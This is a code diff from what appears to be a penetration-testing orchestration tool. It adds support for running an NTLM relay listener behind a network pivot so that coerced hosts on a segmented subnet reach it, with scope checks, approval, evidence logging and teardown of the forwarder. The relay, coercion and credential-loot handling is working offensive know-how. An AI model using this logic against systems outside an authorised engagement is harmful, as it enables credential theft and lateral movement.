@@ -20,6 +20,8 @@ logged. Only changes[] and the dump-done bools are loggable.
 from __future__ import annotations
 
 import json
+import ipaddress
+import contextlib
 import os
 from datetime import datetime, timezone
 
@@ -110,6 +112,33 @@ async def _bring_up(engine, relay_store, session: RelaySession, approver: str) -
     else:
         info = await engine.runner.relay_start(spec)
     session.runner_sid = info.get("id", "")
+    if spec.pivot_id:
+        # The listener is up on the runner; now put a forwarder on the Perch so a coerced host on
+        # the segmented subnet reaches it. The gate re-checks the address, the port and the
+        # forward target (loopback / control network only), and reports the listener id it made.
+        gate = getattr(engine, "gate", None)
+        if gate is None:
+            with contextlib.suppress(Exception):
+                await engine.runner.relay_stop(session.runner_sid)
+            raise PlaybookError("a relay behind a Perch needs the gate: no gate client is configured")
+        try:
+            made = await gate.add_listener(
+                spec.pivot_id, listen_addr=spec.pivot_listen_addr,
+                listen_port=spec.pivot_listen_port, to=f"{spec.listener_ip}:445", proto="tcp",
+            )
+        except Exception as exc:  # noqa: BLE001 -- the runner listener must not be left behind
+            with contextlib.suppress(Exception):
+                await engine.runner.relay_stop(session.runner_sid)
+            session.runner_sid = ""
+            raise PlaybookError(f"the Perch would not take the listener: {exc}") from exc
+        session.pivot_listener_id = int(made.get("id", -1))
+        session.changes.append(ChangeRecord(
+            kind="pivot_listener",
+            object=f"{spec.pivot_listen_addr}:{spec.pivot_listen_port}",
+            value=spec.pivot_id,
+            revert_hint=(f"on pivot {spec.pivot_id}, listener_stop #{session.pivot_listener_id} "
+                         f"({spec.pivot_listen_addr}:{spec.pivot_listen_port})"),
+        ))
     session.status = RelayStatus.listening
     session.approved_by = approver
     relay_store.save()
@@ -117,6 +146,9 @@ async def _bring_up(engine, relay_store, session: RelaySession, approver: str) -
         "relay_started",
         {"session": session.id, "runner_sid": session.runner_sid, "scenario": session.scenario.value,
          "listener_ip": session.listener_ip, "targets": session.targets,
+         "pivot_id": session.pivot_id or None, "pivot_listen_addr": session.pivot_listen_addr or None,
+         "pivot_listen_port": session.pivot_listen_port or None,
+         "pivot_listener_id": session.pivot_listener_id,
          "account": spec.account, "credential_id": session.credential_id or None,
          "timeout_s": spec.timeout_s if session.scenario is Scenario.krbrelayx else None},
         operator=approver,
@@ -127,6 +159,8 @@ async def start_relay(
     engine, relay_store, *, relay_target: str, scenario: str, listener_ip: str,
     requested_by: str = "brain", credential_id: str | None = None,
     account: str | None = None, salt: str | None = None, timeout_s: int | None = None,
+    pivot_id: str | None = None, pivot_listen_addr: str | None = None,
+    pivot_listen_port: int | None = None,
     **options,
 ) -> RelaySession:
     """Propose (and, if a mandate covers it, bring up) a relay listener. Intrusive: scope + approval
@@ -164,6 +198,35 @@ async def start_relay(
             options["timeout_s"] = timeout_s
     elif credential_id or account or salt or timeout_s is not None:
         raise PlaybookError("credential_id, account, salt and timeout_s are options of scenario krbrelayx")
+    if pivot_id or pivot_listen_addr or pivot_listen_port is not None:
+        # a relay behind a Perch: the forwarder is a ligolo listener_add on an ACTIVE pivot, and the
+        # address victims are coerced toward is one of that pivot's allowed addresses.
+        if scen is Scenario.krbrelayx or scen in RESPONDER_SCENARIOS:
+            raise PlaybookError("a relay behind a Perch is an NTLM relay scenario, not krbrelayx or Responder")
+        if not pivot_id or not pivot_listen_addr:
+            raise PlaybookError("a relay behind a Perch needs pivot_id and pivot_listen_addr")
+        pivots = getattr(engine, "pivots", None)
+        pivot = pivots.get(pivot_id) if pivots is not None else None
+        if pivot is None:
+            raise PlaybookError(f"unknown pivot: {pivot_id}")
+        if pivot.status.value != "active":
+            raise PlaybookError(f"pivot {pivot_id} is {pivot.status.value.replace('_', ' ')}: a relay needs a carrying tunnel")
+        try:
+            addr = ipaddress.ip_address(str(pivot_listen_addr).strip())
+        except ValueError as exc:
+            raise PlaybookError(f"pivot_listen_addr is not an address: {exc}") from exc
+        if not any(addr in ipaddress.ip_network(net) for net in pivot.targets):
+            raise PlaybookError(f"pivot_listen_addr {addr} is outside pivot {pivot_id}'s allowed addresses "
+                                f"({', '.join(pivot.targets)})")
+        try:
+            part = engine._scope().partition(str(addr), _INTRUSIVE)
+        except ValueError as exc:
+            raise PlaybookError(str(exc)) from exc
+        if not part.networks(Verdict.allow) + part.networks(Verdict.ask):
+            raise PlaybookError(f"pivot_listen_addr {addr} is outside the scope policy")
+        options.update({"pivot_id": pivot_id, "pivot_listen_addr": str(addr)})
+        if pivot_listen_port is not None:
+            options["pivot_listen_port"] = int(pivot_listen_port)
     try:
         spec = RelayStartSpec(relay_target=relay_target, scenario=scen, listener_ip=listener_ip, **options)
     except (ValueError, TypeError) as exc:
@@ -192,6 +255,8 @@ async def start_relay(
     session = RelaySession(
         scenario=scen, playbook=playbook_id(scen), start_spec=spec, listener_ip=listener_ip,
         action_class=action_class, credential_id=credential_id or "",
+        pivot_id=spec.pivot_id, pivot_listen_addr=spec.pivot_listen_addr,
+        pivot_listen_port=spec.pivot_listen_port if spec.pivot_id else 0,
         requested_target=requested, targets=allowed, scope=partitions,
         requested_by=requested_by,
     )
@@ -306,9 +371,10 @@ async def coerce(
         return session
 
     revealed = engine.depot.reveal([credential_id], requested_by)[0]
+    listener_ip, listener_port = session.coerce_address()
     req = CoerceRequest(
-        victim=record.victim, listener_ip=session.listener_ip, method=meth, domain=domain,
-        username=username, **_secret_kwargs(revealed),
+        victim=record.victim, listener_ip=listener_ip, listener_port=listener_port, method=meth,
+        domain=domain, username=username, **_secret_kwargs(revealed),
     )
     record.decided_by = approver
     result = await engine.runner.relay_coerce(session.runner_sid, req)
@@ -597,6 +663,46 @@ async def refresh(engine, relay_store, session: RelaySession) -> dict:
     return live
 
 
+async def _remove_pivot_listener(engine, session: RelaySession, operator: str) -> bool:
+    """Take the listener_add this session made off its Perch. A failure is LOUD: the change stays
+    open in Left open with its revert hint, and the session note says so. Returns whether it is
+    gone (also True when the session never made one or it was removed already)."""
+    if not session.pivot_id or session.pivot_listener_id is None or session.pivot_listener_removed:
+        return True
+    gate = getattr(engine, "gate", None)
+    pivots = getattr(engine, "pivots", None)
+    pivot = pivots.get(session.pivot_id) if pivots is not None else None
+    if pivot is None or pivot.status.value != "active":
+        # the tunnel that carried the listener is gone: the listener is gone with it
+        session.pivot_listener_removed = True
+        for change in session.changes:
+            if change.kind == "pivot_listener" and not change.reverted:
+                change.reverted = True
+        return True
+    try:
+        if gate is None:
+            raise RuntimeError("no gate client is configured")
+        await gate.remove_listener(session.pivot_id, session.pivot_listener_id)
+    except Exception as exc:  # noqa: BLE001 -- kept on the session as an open listener
+        hint = next((c.revert_hint for c in session.changes
+                     if c.kind == "pivot_listener" and not c.reverted), "")
+        session.note = (session.note + " | WARNING: the listener on pivot "
+                        f"{session.pivot_id} (#{session.pivot_listener_id}) was NOT removed ({exc}); "
+                        f"it stays in Left open -- close it by hand: {hint}").strip(" |")
+        return False
+    session.pivot_listener_removed = True
+    for change in session.changes:
+        if change.kind == "pivot_listener" and not change.reverted:
+            change.reverted = True
+    engine.evidence.append(
+        "relay_pivot_listener_removed",
+        {"session": session.id, "pivot_id": session.pivot_id,
+         "listener_id": session.pivot_listener_id, "operator": operator},
+        operator=operator,
+    )
+    return True
+
+
 async def stop_relay(engine, relay_store, session_id: str, operator: str = "operator") -> RelaySession:
     """Tear the listener down, ingest its loot (secrets->depot, AD writes->ChangeRecords), stop."""
     from .engine import PlaybookError
@@ -607,10 +713,15 @@ async def stop_relay(engine, relay_store, session_id: str, operator: str = "oper
     payload: dict = {}
     # A listener that died is still asked: the runner keeps its record and whatever it wrote until
     # it is stopped, and that is the only way its loot is collected.
-    if session.runner_sid and session.status in (RelayStatus.listening, RelayStatus.failed):
-        payload = await engine.runner.relay_stop(session.runner_sid)
-        # A failure here propagates on purpose: the session stays "listening" (the listener may be
-        # up), so the kill switch keeps trying to tear it down.
+    try:
+        if session.runner_sid and session.status in (RelayStatus.listening, RelayStatus.failed):
+            payload = await engine.runner.relay_stop(session.runner_sid)
+            # A failure here propagates on purpose: the session stays "listening" (the listener may be
+            # up), so the kill switch keeps trying to tear it down.
+    finally:
+        # The Perch forwarder is taken off even if the runner would not answer: with no relay
+        # behind it, an inbound coercion lands nowhere, and it must not outlive the session.
+        await _remove_pivot_listener(engine, session, operator)
     summary = _ingest(engine, session, payload)
     session.status = RelayStatus.stopped
     if payload.get("lost"):
@@ -637,6 +748,7 @@ async def stop_all(engine, relay_store, runner) -> list[str]:
                 payload = await runner.relay_stop(session.runner_sid)
             except Exception:  # a dead/unreachable runner must not stop us tearing the rest down
                 payload = {}
+        await _remove_pivot_listener(engine, session, "kill-switch")
         _ingest(engine, session, payload)
         session.status = RelayStatus.stopped
         session.note = (session.note + " | stopped by kill switch").strip(" |")
